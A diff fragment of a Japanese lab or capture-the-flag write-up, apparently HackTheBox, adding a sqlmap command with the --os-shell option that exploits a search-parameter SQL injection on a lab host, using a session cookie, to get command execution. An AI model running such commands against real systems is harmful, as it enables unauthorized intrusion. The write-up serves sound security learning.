@@ -93,8 +93,12 @@ Webサイトにログインすると、検索窓くらいしかない。
 SQL Injectionが怪しいところ。
 
 #sqlmap というコマンドの```--os-shell```というオプションで、SQL Injection経由でコマンドを実行できるという。(問題文に書いてる)
+c
+```
+$ sqlmap --os-shell  -u http://10.129.42.21/dashboard.php?search=aaa --cookie="PHPSESSID=acnj5ektv41ol13m3uu6fvjiic"
 
 
+```
 
 
 
